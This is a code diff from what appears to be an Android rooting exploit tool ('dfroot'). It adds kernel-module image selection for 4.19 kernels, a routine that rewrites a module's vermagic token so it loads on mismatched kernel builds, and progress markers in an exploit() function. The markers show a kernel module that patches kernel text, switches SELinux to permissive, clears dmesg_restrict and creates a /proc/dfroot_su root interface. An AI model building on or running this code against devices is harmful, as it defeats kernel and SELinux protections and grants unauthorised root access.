@@ -834,6 +834,11 @@ extern char splice_helper_start[], splice_helper_end[];
 
 struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
 
+/* 4.19 的三顆 LKM 位址表各自綁一顆 kernel build：
+ * The 4.19 LKM is one shared image: the module resolves symbols by name via
+ * kallsyms_lookup_name (static table only as fallback), so PAR-H0 / PAR-A0 /
+ * PRS-A0 all load the same blob; only the vermagic release token is rewritten
+ * per device before insmod. */
 static const struct KoImage *select_ko_image(int andr, int major, int minor) {
     static const struct KoImage imgs[] = {
         {12, 4, 19, dfroot_ko_12_4_19_start, dfroot_ko_12_4_19_end},
@@ -846,6 +851,8 @@ static const struct KoImage *select_ko_image(int andr, int major, int minor) {
         {16, 6, 12, dfroot_ko_16_6_12_start, dfroot_ko_16_6_12_end},
         {17, 6, 18, dfroot_ko_17_6_18_start, dfroot_ko_17_6_18_end},
     };
+    if (major == 4 && minor == 19)
+        return &imgs[0];
     const struct KoImage *fb = NULL;
     for (size_t i = 0; i < sizeof(imgs)/sizeof(imgs[0]); i++) {
         if (imgs[i].kver_major != major || imgs[i].kver_minor != minor) continue;
@@ -863,15 +870,16 @@ static int read_device_versions(int *andr, int *major, int *minor) {
     if (!m) {
         printf("uname -r is missing Android version, trying getprop\n");
 
-        char vendor_ver[5];
+        char vendor_ver[5] = {0};
         char release[15];
 
         FILE *f = popen("getprop ro.vendor.build.version.release", "r");
-        fgets(vendor_ver, sizeof(vendor_ver), f);
-        pclose(f);
+        if (f) {
+            if (!fgets(vendor_ver, sizeof(vendor_ver), f)) vendor_ver[0] = '\0';
+            pclose(f);
+        }
 
-        sprintf(release, "android");
-        sprintf(eos(release), "%s", vendor_ver);
+        snprintf(release, sizeof(release), "android%s", vendor_ver);
 
         m = release;
     }
@@ -997,6 +1005,43 @@ static int patch_helper(void) {
     return 0;
 }
 
+/* SM8250 的 4.19.113 有多个 build（g1ed58dd8e3ec / gfd92aff73417 / g35d66f37c1f3 / g957c7e270183），
+ * 内嵌 ko 只带其中一个的 vermagic token。loader 只比这个 token，所以写入前把
+ * token 改成当前内核的 release —— 仅在两者等长时改写（本树所有 g<sha> tag 都等长）。 */
+static void align_ko_vermagic(char *buf, size_t len) {
+    static const char key[] = "vermagic=";
+    const size_t klen = sizeof(key) - 1;
+    struct utsname u;
+    if (uname(&u) != 0) return;
+    for (size_t i = 0; i + klen < len; i++) {
+        if (i > 0 && buf[i - 1] != '\0') continue;
+        if (memcmp(buf + i, key, klen) != 0) continue;
+        char *p = buf + i + klen;
+        char *sp = memchr(p, ' ', len - (size_t)(p - buf));
+        if (!sp) return;
+        char *nul = memchr(sp, '\0', len - (size_t)(sp - buf));
+        if (!nul) return;
+        size_t oldlen = (size_t)(sp - p), newlen = strlen(u.release);
+        if (newlen <= oldlen) {
+            if (oldlen != newlen || memcmp(p, u.release, newlen) != 0) {
+                char old[64] = {0};
+                memcpy(old, p, oldlen < sizeof(old) - 1 ? oldlen : sizeof(old) - 1);
+                if (newlen < oldlen) {
+                    size_t tail = (size_t)(nul - sp);
+                    memmove(p + newlen, sp, tail);
+                    memset(p + newlen + tail, 0, oldlen - newlen);
+                }
+                memcpy(p, u.release, newlen);
+                printf("vermagic: %s -> %s\n", old, u.release);
+            }
+        } else {
+            printf("vermagic: blob token %zu B < kernel %zu B, left unchanged\n",
+                   oldlen, newlen);
+        }
+        return;
+    }
+}
+
 static int patch_ko(void) {
     int andr = 0, major = 0, minor = 0;
     if (read_device_versions(&andr, &major, &minor) != 0) {
@@ -1015,6 +1060,8 @@ static int patch_ko(void) {
     char *orig = malloc(len);
     if (!orig) { printf("patch: %s - original alloc failed\n", libcxx_ko_target); free(buf); return -1; }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
+    if (major == 4 && minor == 19)
+        align_ko_vermagic(buf, len);
     size_t restorable = 0;
     int ret = patch_file_cbc_ex(libcxx_ko_target, buf, len, 0, 1,
                                 orig, len, &restorable);
@@ -1267,6 +1314,12 @@ static int exploit(void) {
         int         rc;
     } markers[] = {
         { "/dev/df",    "libc++: loading custom module", -1 },
+        { "/dev/dfk1",  "lkm: patch-text resolved", -1 },
+        { "/dev/dfk2",  "lkm: crash_dump64 cache dropped", -1 },
+        { "/dev/dfk3",  "lkm: SELinux permissive, dmesg_restrict cleared", -1 },
+        { "/dev/dfk4",  "lkm: /proc/dfroot_su created", -1 },
+        { "/dev/dfke1", "lkm: ERROR - aarch64_insn_patch_text missing", 1 },
+        { "/dev/dfke2", "lkm: ERROR - selinux_state missing or address mismatch", 1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap", -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file", -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed", 1 },
